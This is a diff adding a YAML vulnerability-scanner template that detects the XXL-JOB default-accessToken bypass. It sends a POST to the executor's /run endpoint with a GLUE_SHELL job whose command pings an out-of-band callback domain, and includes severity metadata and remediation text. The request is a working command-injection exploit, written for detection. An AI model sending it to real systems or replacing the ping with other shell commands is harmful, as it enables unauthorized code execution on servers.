@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1133
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /run
+    Headers: |-
+      Content-Type: application/json
+      XXL-JOB-ACCESS-TOKEN: default_token
+    PostData: '{"jobId": 287040,"executorHandler": "demoJobHandler","executorParams": "demoJobHandler","executorBlockStrategy": "COVER_EARLY","executorTimeout": 0,"logId": 1,"logDateTime": 1586629003729,"glueType": "GLUE_SHELL","glueSource": "ping $oobDomain","glueUpdatetime": 1586699003758,"broadcastIndex": 0,"broadcastTotal": 0}'
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入 ping/curl 反连域名（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - auth-bypass
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XXL-JOB默认accessToken权限绕过漏洞
+    Description: |-
+      XXL-JOB 默认配置下，用于调度通讯的 accessToken 不是随机生成的，而是使用 application.properties 配置文件中的默认值。在实际使用中如果没有修改默认值，攻击者可利用此绕过认证调用 executor，执行任意代码，从而获取服务器权限。
+      命令注入 ping/curl 反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app.name="XXL-JOB"
+  en:
+    Name: XXL-JOBaccessToken Remote Command Execution (OOB)
+    Description: |-
+      Command injection pings/curls the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: XXL-JOBaccessToken
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
